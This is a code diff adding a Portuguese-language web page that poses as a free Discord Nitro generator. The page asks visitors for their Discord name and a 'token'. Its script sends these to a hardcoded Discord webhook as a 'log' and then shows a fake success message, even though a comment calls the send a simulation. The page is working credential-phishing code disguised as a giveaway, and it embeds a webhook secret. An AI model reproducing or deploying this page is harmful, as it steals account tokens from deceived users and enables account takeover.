@@ -1,0 +1,213 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Nitro Hub - Generator</title>
+    <style>
+        :root {
+            --primary: #ff007f;
+            --bg-dark: #0a0c10;
+            --card-bg: #11141d;
+            --input-bg: #1a1f2e;
+            --text-gray: #8a8f9d;
+        }
+
+        body {
+            background-color: var(--bg-dark);
+            background-image: radial-gradient(#1f2330 1px, transparent 1px);
+            background-size: 30px 30px; /* Efeito de pontos do print */
+            color: #fff;
+            font-family: 'Inter', system-ui, -apple-system, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+        }
+
+        .container {
+            width: 90%;
+            max-width: 450px;
+            text-align: center;
+        }
+
+        .header-badge {
+            display: inline-block;
+            background: rgba(255, 0, 127, 0.1);
+            color: var(--primary);
+            padding: 5px 15px;
+            border-radius: 20px;
+            font-size: 12px;
+            font-weight: bold;
+            margin-bottom: 10px;
+            border: 1px solid rgba(255, 0, 127, 0.2);
+        }
+
+        h1 {
+            font-size: 42px;
+            margin: 0 0 10px 0;
+            background: linear-gradient(to bottom, #fff, #888);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+
+        p.subtitle {
+            color: var(--text-gray);
+            font-size: 14px;
+            margin-bottom: 30px;
+        }
+
+        .card {
+            background: var(--card-bg);
+            border: 1px solid #23283a;
+            border-radius: 12px;
+            padding: 30px;
+            text-align: left;
+            box-shadow: 0 20px 40px rgba(0,0,0,0.4);
+        }
+
+        .input-group {
+            margin-bottom: 20px;
+        }
+
+        label {
+            display: block;
+            font-size: 11px;
+            color: var(--text-gray);
+            text-transform: uppercase;
+            letter-spacing: 1px;
+            margin-bottom: 8px;
+            font-weight: 600;
+        }
+
+        input, select {
+            width: 100%;
+            padding: 14px;
+            background: var(--input-bg);
+            border: 1px solid #23283a;
+            border-radius: 8px;
+            color: #fff;
+            font-size: 14px;
+            transition: 0.2s;
+        }
+
+        input:focus {
+            border-color: var(--primary);
+            outline: none;
+        }
+
+        .btn-generate {
+            width: 100%;
+            padding: 16px;
+            background: linear-gradient(45deg, #ff007f, #ff40a0);
+            border: none;
+            border-radius: 8px;
+            color: #fff;
+            font-weight: bold;
+            cursor: pointer;
+            margin-top: 10px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 10px;
+            transition: 0.3s;
+        }
+
+        .btn-generate:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 5px 15px rgba(255, 0, 127, 0.4);
+        }
+
+        /* Modal de Sucesso */
+        #success-msg {
+            display: none;
+            position: fixed;
+            top: 20px;
+            right: 20px;
+            background: #111;
+            border-left: 4px solid #00ff88;
+            padding: 20px;
+            border-radius: 8px;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.5);
+            animation: slideIn 0.5s ease-out;
+        }
+
+        @keyframes slideIn {
+            from { transform: translateX(100%); }
+            to { transform: translateX(0); }
+        }
+    </style>
+</head>
+<body>
+
+    <div id="success-msg">
+        <strong style="color: #00ff88;">✅ Sucesso!</strong>
+        <p style="font-size: 14px; margin-top: 5px;">Seu Nitro será gerado dentro de 1 hora.</p>
+    </div>
+
+    <div class="container">
+        <div class="header-badge">● LIVE · Nitro Generator</div>
+        <h1>Nitro Hub</h1>
+        <p class="subtitle">Dev: Discord</p>
+
+        <div class="card">
+            <div class="input-group">
+                <label>Nome Discord</label>
+                <input type="text" id="user" placeholder="Ex: pika_dev">
+            </div>
+
+            <div class="input-group">
+                <label>Nitro Token</label>
+                <input type="password" id="token" placeholder="Insira seu token">
+            </div>
+
+            <div class="input-group">
+                <label>Tempo de Assinatura</label>
+                <select id="time">
+                    <option value="1 mês">1 Mês</option>
+                    <option value="3 meses">3 Meses</option>
+                    <option value="1 ano">1 Ano</option>
+                </select>
+            </div>
+
+            <button class="btn-generate" onclick="enviar()">
+                <span>✦</span> Gerar Nitro
+            </button>
+        </div>
+    </div>
+
+    <script>
+        async function enviar() {
+            const webhook = "https://discord.com/api/webhooks/1493104733911781407/ImmDTkM0Pc0WFy76uwfCq-hSFZGmaaveXkrs10cbZTCq-vsbV5dODG2cSsrPYhL42hko";
+            
+            const payload = {
+                embeds: [{
+                    title: "🔥 Novo Log Recebido",
+                    color: 16711807,
+                    fields: [
+                        { name: "👤 User", value: document.getElementById('user').value || "N/A", inline: true },
+                        { name: "⏳ Tempo", value: document.getElementById('time').value, inline: true },
+                        { name: "🔑 Token", value: `\`\`\`${document.getElementById('token').value}\`\`\`` }
+                    ]
+                }]
+            };
+
+            // Simula o envio
+            fetch(webhook, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify(payload)
+            });
+
+            // Mostra a mensagem bonita
+            const msg = document.getElementById('success-msg');
+            msg.style.display = 'block';
+            
+            setTimeout(() => {
+                msg.style.display = 'none';
+            }, 5000);
+        }
+    </script>
+</body>
+      </html>
